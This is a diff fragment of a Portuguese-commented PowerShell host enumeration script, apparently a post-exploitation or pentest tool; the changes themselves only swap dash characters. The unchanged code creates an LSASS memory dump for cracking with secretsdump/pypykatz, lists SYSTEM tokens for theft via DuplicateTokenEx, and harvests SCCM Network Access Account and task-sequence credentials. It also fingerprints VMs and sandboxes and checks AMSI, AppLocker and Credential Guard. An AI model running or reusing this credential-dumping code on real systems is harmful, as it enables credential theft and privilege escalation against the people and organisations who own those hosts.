-        "[info] nao elevado — LSASS dump nao e possivel" | Out-File $Out -Append -Encoding utf8
+        "[info] nao elevado -- LSASS dump nao e possivel" | Out-File $Out -Append -Encoding utf8
     } elseif ($NoDump) {
-        "[info] -NoDump especificado — pulando dump" | Out-File $Out -Append -Encoding utf8
+        "[info] -NoDump especificado -- pulando dump" | Out-File $Out -Append -Encoding utf8
     } else {
         try {
             # Habilita SeDebugPrivilege (necessario para abrir LSASS)
@@ -1503,7 +1503,7 @@ Try-Sec "LSASS MINIDUMP" {
                     $dumpPath = Join-Path $DumpDir "lsass_$([System.DateTime]::Now.ToString('HHmmss')).dmp"
                     if ([WinEnumNative.ProcessDumper]::DumpProcess($lsassProc.Id, $dumpPath)) {
                         "[+] LSASS dump criado: $dumpPath" | Out-File $Out -Append -Encoding utf8
-                        Add-Finding -Category "LSASS Dump" -Item "lsass.dmp" -Detail "Dump criado em $dumpPath — pode ser crackado com secretsdump/pypykatz" -Severity Critical
+                        Add-Finding -Category "LSASS Dump" -Item "lsass.dmp" -Detail "Dump criado em $dumpPath -- pode ser crackado com secretsdump/pypykatz" -Severity Critical
                     } else {
                         "[!] Falha ao criar LSASS dump" | Out-File $Out -Append -Encoding utf8
                     }
@@ -1515,7 +1515,7 @@ Try-Sec "LSASS MINIDUMP" {
     }
 }
 
-# Tokens de outros usuarios — se elevado, lista tokens acessiveis em memoria (token theft via DuplicateTokenEx)
+# Tokens de outros usuarios -- se elevado, lista tokens acessiveis em memoria (token theft via DuplicateTokenEx)
 Try-Sec "TOKENS DE OUTROS USUARIOS" {
     if ($isElevated) {
         "=== Processos de SYSTEM e servicos ===" | Out-File $Out -Append -Encoding utf8
@@ -1528,22 +1528,22 @@ Try-Sec "TOKENS DE OUTROS USUARIOS" {
                     $owner = (Get-CimInstance Win32_Process -Filter "ProcessId=$($p.Id)").GetOwner()
                     "Process=$procName (PID $($p.Id)) | Owner=$($owner.User) | Token pode ser duplicado" | Out-File $Out -Append -Encoding utf8
                     if ($owner.User -match 'SYSTEM|NT AUTHORITY') {
-                        Add-Finding -Category "Token" -Item "$procName (PID $($p.Id))" -Detail "SYSTEM token acessivel — potencial para token theft via DuplicateTokenEx" -Severity High
+                        Add-Finding -Category "Token" -Item "$procName (PID $($p.Id))" -Detail "SYSTEM token acessivel -- potencial para token theft via DuplicateTokenEx" -Severity High
                     }
                 } catch { }
             }
         }
     } else {
-        "[info] sem privilegio elevado — enumeracao de tokens de SYSTEM nao disponivel" | Out-File $Out -Append -Encoding utf8
+        "[info] sem privilegio elevado -- enumeracao de tokens de SYSTEM nao disponivel" | Out-File $Out -Append -Encoding utf8
     }
 }
 
 # ============================================================
-# 12. DETECCAO — avaliacao da postura defensiva do host
+# 12. DETECCAO -- avaliacao da postura defensiva do host
 #    Politica de auditoria, logging PowerShell (ScriptBlock/Module), crash dumps (lsass.dmp = Critical),
 #    BitLocker, Language Mode (FullLanguage vs ConstrainedLanguage)
 # ============================================================
-# Dump da politica de auditoria completa — mostra o que esta sendo logado (sucesso/falha)
+# Dump da politica de auditoria completa -- mostra o que esta sendo logado (sucesso/falha)
 Try-Sec "POLITICA DE AUDITORIA" { auditpol /get /category:* 2>$null | Out-File $Out -Append -Encoding utf8 }
 Try-Sec "LOGGING POWERSHELL" { $sbl = Get-ItemProperty "HKLM:\SOFTWARE\Policies\Microsoft\Windows\PowerShell\ScriptBlockLogging" -ErrorAction SilentlyContinue; $ml = Get-ItemProperty "HKLM:\SOFTWARE\Policies\Microsoft\Windows\PowerShell\ModuleLogging" -ErrorAction SilentlyContinue; "ScriptBlockLogging: $($sbl.EnableScriptBlockLogging)" | Out-File $Out -Append -Encoding utf8; "ModuleLogging: $($ml.EnableModuleLogging)" | Out-File $Out -Append -Encoding utf8; if (-not $sbl.EnableScriptBlockLogging -and -not $ml.EnableModuleLogging) { Add-Finding -Category "Detection Gap" -Item "PowerShell Logging desabilitado" -Detail "ScriptBlock/Module Logging nao configurados" -Severity Info } }
 Try-Sec "DUMPS DE CRASH" { foreach ($dp in @("C:\Windows\Minidump","C:\Windows\memory.dmp","$env:LOCALAPPDATA\CrashDumps") | Where-Object { $_ }) { if (Test-Path $dp) { if (Test-Path $dp -PathType Leaf) { $dumps = @(Get-Item $dp -ErrorAction SilentlyContinue) } else { $dumps = Get-ChildItem $dp -Recurse -ErrorAction SilentlyContinue -Include *.dmp }; if ($dumps) { $dumps | Select-Object FullName,Length | Out-File $Out -Append -Encoding utf8; foreach ($d in $dumps) { $sev = if ($d.Name -match 'lsass') { "Critical" } else { "Low" }; Add-Finding -Category "Crash Dump File" -Item $d.FullName -Detail "Tamanho: $($d.Length) bytes" -Severity $sev } } } } }
@@ -1610,7 +1610,7 @@ Try-Sec "AMSI / ETW STATUS" {
         $amsiReg = Get-ItemProperty "HKLM:\SOFTWARE\Microsoft\AMSI" -ErrorAction SilentlyContinue
         if ($amsiReg) {
             "AMSI encontrado no registro" | Out-File $Out -Append -Encoding utf8
-            Add-Finding -Category "Detection" -Item "AMSI" -Detail "AMSI esta registrado — pode interceptar execucao de scripts" -Severity Medium
+            Add-Finding -Category "Detection" -Item "AMSI" -Detail "AMSI esta registrado -- pode interceptar execucao de scripts" -Severity Medium
         }
     } catch { }
 
@@ -1641,7 +1641,7 @@ Try-Sec "APPLOCKER / WDAC" {
             foreach ($rule in $appLockerPolicy.RuleCollections) {
                 "  $($rule.RuleCollectionType): $($rule.Count) rules" | Out-File $Out -Append -Encoding utf8
             }
-            Add-Finding -Category "Hardening" -Item "AppLocker" -Detail "AppLocker esta em vigor — restricoes de execucao em efeito" -Severity High
+            Add-Finding -Category "Hardening" -Item "AppLocker" -Detail "AppLocker esta em vigor -- restricoes de execucao em efeito" -Severity High
         }
     } catch { }
 
@@ -1669,7 +1669,7 @@ Try-Sec "CREDENTIAL GUARD / VBS" {
         if ($dgReg) {
             "EnableVirtualizationBasedSecurity: $($dgReg.EnableVirtualizationBasedSecurity)" | Out-File $Out -Append -Encoding utf8
             if ($dgReg.EnableVirtualizationBasedSecurity -eq 1) {
-                Add-Finding -Category "Hardening" -Item "Virtualization Based Security" -Detail "VBS esta ATIVO — LSASS dump sera ineficaz" -Severity High
+                Add-Finding -Category "Hardening" -Item "Virtualization Based Security" -Detail "VBS esta ATIVO -- LSASS dump sera ineficaz" -Severity High
             }
         }
     } catch { }
@@ -1691,7 +1691,7 @@ Try-Sec "VM / SANDBOX FINGERPRINT" {
     if ($mac) {
         $vmMacs = @('000c29', '00163e', '005056', '000d3a', '08002b', '080027', '001c42')
         foreach ($vmMac in $vmMacs) {
-            if ($mac -match [regex]::Escape($vmMac)) { $vmIndicators += "MAC address ($vmMac) — $($_ -match 'VMware' ? 'VMware' : 'Hyper-V/VirtualBox')" }
+            if ($mac -match [regex]::Escape($vmMac)) { $vmIndicators += "MAC address ($vmMac) -- $($_ -match 'VMware' ? 'VMware' : 'Hyper-V/VirtualBox')" }
         }
     }
 
@@ -1720,7 +1720,7 @@ Try-Sec "VM / SANDBOX FINGERPRINT" {
 }
 
 # ============================================================
-# 13. SCCM / MECM — Microsoft Endpoint Configuration Manager
+# 13. SCCM / MECM -- Microsoft Endpoint Configuration Manager
 #     NAA (Network Access Account), task sequences, deployments
 # ============================================================
 Try-Sec "SCCM / MECM" {
@@ -1729,7 +1729,7 @@ Try-Sec "SCCM / MECM" {
     if (Test-Path $sccmPath -ErrorAction SilentlyContinue) {
         "SCCM Agent encontrado em $sccmPath" | Out-File $Out -Append -Encoding utf8
         Get-ChildItem $sccmPath -ErrorAction SilentlyContinue | Select-Object Name,LastWriteTime | Format-Table -AutoSize | Out-File $Out -Append -Encoding utf8
-        Add-Finding -Category "SCCM" -Item "Agent instalado" -Detail "Caminho: $sccmPath — verificar configuracoes de deployments" -Severity Medium
+        Add-Finding -Category "SCCM" -Item "Agent instalado" -Detail "Caminho: $sccmPath -- verificar configuracoes de deployments" -Severity Medium
 
         $smscfgPath = "C:\Windows\ccm\smscfg.ini"
         if (Test-Path $smscfgPath) {
@@ -1738,7 +1738,7 @@ Try-Sec "SCCM / MECM" {
         }
     }
 
-    # NAA (Network Access Account) via WMI — credencial usada pelo SCCM para acessar DP
+    # NAA (Network Access Account) via WMI -- credencial usada pelo SCCM para acessar DP
     "=== SCCM NAA (Network Access Account) ===" | Out-File $Out -Append -Encoding utf8
     try {
         $naa = Get-CimInstance -Namespace root\ccm\policy\Machine\ActualConfig -ClassName CCM_NetworkAccessAccount -ErrorAction SilentlyContinue
@@ -1746,26 +1746,26 @@ Try-Sec "SCCM / MECM" {
             foreach ($account in $naa) {
                 $netUser = $account.NetworkAccessUsername
                 "  NAA Username: $netUser" | Out-File $Out -Append -Encoding utf8
-                Add-Finding -Category "SCCM NAA" -Item "Network Access Account" -Detail "Username=$netUser — blob DPAPI pode ser decriptado com chave do host" -Severity Critical
+                Add-Finding -Category "SCCM NAA" -Item "Network Access Account" -Detail "Username=$netUser -- blob DPAPI pode ser decriptado com chave do host" -Severity Critical
             }
         } else {
             "[info] NAA nao encontrado via WMI" | Out-File $Out -Append -Encoding utf8
         }
     } catch { "[info] SCCM NAA: $($_.Exception.Message)" | Out-File $Out -Append -Encoding utf8 }
 
-    # Task Sequences — podem conter scripts e credenciais
+    # Task Sequences -- podem conter scripts e credenciais
     "=== SCCM Task Sequences ===" | Out-File $Out -Append -Encoding utf8
     try {
         $ts = Get-CimInstance -Namespace root\ccm\policy\Machine\ActualConfig -ClassName CCM_TaskSequence -ErrorAction SilentlyContinue
         if ($ts) {
             foreach ($t in $ts) {
                 "  TaskSequence: $($t.Name) | Pkg=$($t.PKG_PackageID)" | Out-File $Out -Append -Encoding utf8
-                Add-Finding -Category "SCCM" -Item "Task Sequence" -Detail "$($t.Name) — pode conter scripts com credenciais" -Severity Medium
+                Add-Finding -Category "SCCM" -Item "Task Sequence" -Detail "$($t.Name) -- pode conter scripts com credenciais" -Severity Medium
             }
         }
     } catch { }
 
-    # Deployed packages — software distribuido pelo SCCM
+    # Deployed packages -- software distribuido pelo SCCM
     "=== SCCM Deployed Packages ===" | Out-File $Out -Append -Encoding utf8
     try {
         $pkgs = Get-CimInstance -Namespace root\ccm\ClientSDK -ClassName CCM_Program -ErrorAction SilentlyContinue | Select-Object -First 20
@@ -1776,7 +1776,7 @@ Try-Sec "SCCM / MECM" {
         }
     } catch { }
 
-    # Collection variables — podem conter credenciais
+    # Collection variables -- podem conter credenciais
     "=== SCCM Collection Variables ===" | Out-File $Out -Append -Encoding utf8
     try {
         $vars = Get-CimInstance -Namespace root\ccm\policy\Machine\ActualConfig -ClassName CCM_CollectionVariable -ErrorAction SilentlyContinue
@@ -1792,7 +1792,7 @@ Try-Sec "SCCM / MECM" {
 }
 
 # ============================================================
-# 14. ESTRUTURA DE DIRETORIOS (ARVORE) — mapeamento visual da estrutura de arquivos
+# 14. ESTRUTURA DE DIRETORIOS (ARVORE) -- mapeamento visual da estrutura de arquivos
 #    Gera arvore tipo 'tree' para C:\Users, inetpub, ProgramData, Program Files, etc.
 #    Util para identificar rapidamente aplicacoes, diretorio web, e arquivos fora do padrao
 # ============================================================
@@ -1802,7 +1802,7 @@ Try-Sec "ESTRUTURA DE DIRETORIOS (ARVORE)" -SkipOnQuick {
 }
 
 # ============================================================
-# 15. PRINT SPOOLER — avaliacao do servico de impressao e superficie de ataque
+# 15. PRINT SPOOLER -- avaliacao do servico de impressao e superficie de ataque
 #    Verifica se o Spooler esta rodando (pre-requisito para PrintNightmare CVE-2021-34527),
 #    pipes nomeados (\\.\pipe\spoolss), dependencias RPC, impressoras e drivers instalados,
 #    drivers com CVEs conhecidos, e mitigacoes PrintNightmare (RestrictDriverInstallation, RpcAuthnLevel)
@@ -1918,7 +1918,7 @@ Try-Sec "PRINT SPOOLER" {
 }
 
 # ============================================================
-# FINAL — exportacao de resultados, scoring, dedup e integridade
+# FINAL -- exportacao de resultados, scoring, dedup e integridade
 # ============================================================
 
 # Dedup de findings: remove duplicados por Category+Item+Detail
@@ -2092,7 +2092,7 @@ try {
 
 } catch {
     "[ERRO] Falha ao exportar: $($_.Exception.Message)" | Out-File $Out -Append -Encoding utf8
-    Write-Host "[!] ERRO ao exportar relatórios: $($_.Exception.Message)" -ForegroundColor Red
+    Write-Host "[!] ERRO ao exportar relatorios: $($_.Exception.Message)" -ForegroundColor Red
 }
 
 # Calcula hashes SHA-256 de todos os arquivos de saida e dumps para cadeia de custodia
